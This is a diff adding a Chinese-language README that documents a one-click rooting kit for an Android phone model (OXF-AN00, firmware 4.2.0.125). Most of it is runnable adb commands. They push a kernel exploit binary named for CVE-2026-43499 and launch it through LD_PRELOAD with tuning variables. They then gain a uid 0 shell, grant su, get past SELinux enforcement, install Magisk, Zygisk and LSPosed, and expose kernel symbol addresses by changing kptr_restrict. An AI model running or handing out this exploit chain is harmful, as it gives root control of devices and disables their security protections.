@@ -1,0 +1,116 @@
+# repro/ — 一键复现（OXF-AN00）
+
+## 前置
+
+1. **adb 在 PATH**，或设环境变量 `REPRO_ADB=/path/to/adb`。
+2. **设备已开 USB 调试**，USB 连接方式选「传输文件」。
+3. 二进制：本仓库 `repro/bin/` 已带**用本包编译好**的三件套
+   （`cve-2026-43499` / `cve-exp64` / `hu`）。要自己编：
+
+   ```bash
+   cd ../lion-port && NDK=/path/to/android-ndk bash build_oxf_an00.sh
+   # 产物同时落到 ../repro/bin/
+   ```
+
+> 上机前建议先离线自检：
+> `python ../tools/verify_offsets.py --binary bin/cve-2026-43499`
+
+## 没有 bash 的 Windows 环境（实测走法）
+
+2026-12-05 在一台 OXF-AN00 / 4.2.0.125 上就是用 adb 直接跑的（当时没有 bash）：
+
+```powershell
+adb push bin/cve-2026-43499 /data/local/tmp/cve.so
+adb shell chmod 755 /data/local/tmp/cve.so
+
+adb shell "LD_PRELOAD=/data/local/tmp/cve.so EXP_LOG=1 ROOTSVC=1 SVC_SID=73 \
+  SVC_FINAL_INIT=1 SVC_CTX_NAME=off EXPLOIT_ATTEMPTS=8 SVC_PERM=1 \
+  SKIP_CGROUP=1 SKIP_HU=1 NO_KEEPER=1 /system/bin/true"
+
+adb push bin/hu /data/local/tmp/hu
+adb shell "chmod 755 /data/local/tmp/hu"
+adb shell "/data/local/tmp/hu -c id"          # uid=0(root)
+
+# permissive 真判据
+adb shell "/data/local/tmp/hu -c 'mkdir -p /data/local/tmp/mt; mount -t tmpfs none /data/local/tmp/mt && echo MOUNT_OK'"
+```
+
+两个实测中会碰到的小点：
+
+1. **`rootsvc: hu deploy ok=0`** —— 中继往 `/dev/.hagisk_dev/hu` 投放失败（本机 `/dev`
+   不可建目录）。不影响 root 服务（走 `@wlz_hu_v3` socket），手动 push `hu` 即可。
+2. **`su` 首次 `Permission denied`** —— shell（uid 2000）还没授权：
+
+   ```bash
+   adb shell "/data/local/tmp/hu -c 'sh /data/local/tmp/grant.sh 2000'"
+   ```
+
+   Magisk 安装用 `repro/payload` 那套文件（见仓库根 `IonStack-EBG-main/repro/payload`），
+   或用 `一键root.bat`。
+
+## 环境变量
+
+| 变量 | 默认 | 说明 |
+| --- | --- | --- |
+| `REPRO_ADB` | `adb` | adb 路径 |
+| `PERF_LEAK` | `$HERE/bin/perf_leak` | KASLR 采样工具（可选） |
+| `SYMBOLS` | — | `symbols_*.txt`（`perf_leak` 反算 base 用，可选） |
+
+`PERF_LEAK` / `SYMBOLS` 只在 `run_oxf_an00.sh` 的 base 计算分支用到。
+若 `cve-2026-43499` 自己能走 tracefs 泄露 KASLR，可以不提供。
+
+## 用法
+
+```bash
+# 提权 + Magisk（脚本会主动 reboot，约 3-5 分钟）
+bash run_oxf_an00.sh 2 --perf
+
+# 只提权，不装 Magisk
+bash run_oxf_an00.sh 2 --perf --no-magisk
+
+# 本 boot 已 root，只补装后面几层
+bash run_oxf_an00.sh 1 --no-reboot
+```
+
+Windows 用户直接双击 `一键root.bat`。
+
+## 脚本
+
+| 文件 | 作用 |
+| --- | --- |
+| `run_oxf_an00.sh` | 主入口：reboot → base 泄露 → 提权 → Magisk → 自检 |
+| `run_oxf_an00_ebg.sh` | 上游 EBG 风格（detached 提权 + Zygisk 阶段）。detached 在本机未必稳，仅作参考 |
+| `zy0.sh` | 写 magisk setting `zygisk=0`（Magisk 31.1 无内置 Zygisk，需先关掉） |
+| `oc_zygisk.sh` | `stop` → `zygiskd` → `start`。**不推荐**，见 `docs/踩坑记录.md`（Zygisk 必须在 post-fs-data 之前起） |
+| `一键root.bat` | Windows 包装 |
+| `00_check.bat` / `10_root.bat` / `soft_reboot.bat` / `模块加载器.bat` | 辅助 |
+
+## Zygisk / LSPosed
+
+模块（`zygisksu` / `zygisk_lsposed`）持久化在 `/data/adb/modules/`，**不需要每次重装**。
+但 live 安装没有真正的 `post-fs-data`，所以要手动触发：
+
+```bash
+adb shell "su -c 'sh /data/local/tmp/magisk-adb/setup.sh up'"
+```
+
+`magisk --install-module` 装完模块落在 `/data/adb/modules_update/`，
+`setup.sh up`（或重启）后才会迁移到 `/data/adb/modules/`。
+
+## 验证
+
+```bash
+adb shell "su -c id"
+adb shell "/debug_ramdisk/magisk -v"
+adb shell "su -c 'mount -t tmpfs none /data/local/tmp/mt && echo MOUNT_OK'"   # ★ permissive 真判据
+adb shell "su -c 'grep -ci zygisk /proc/\$(pidof zygote64)/maps'"            # Zygisk
+adb shell "su -c 'ps -A | grep -w lspd'"                                     # LSPosed
+
+# 复核本机偏移是否真的对（root 之后）
+adb shell "su -c 'echo 0 > /proc/sys/kernel/kptr_restrict; \
+  grep -E \" (_text|selinux_state|ashmem_misc|init_cred)$\" /proc/kallsyms; \
+  echo 2 > /proc/sys/kernel/kptr_restrict'"
+```
+
+> **不要用 `getenforce` 判断 permissive**：本 build `CONFIG_SECURITY_SELINUX_DEVELOP=n`，
+> `getenforce` 恒为 `Enforcing`（设计如此）。只能看「需要 MAC 放行的操作」是否成功。
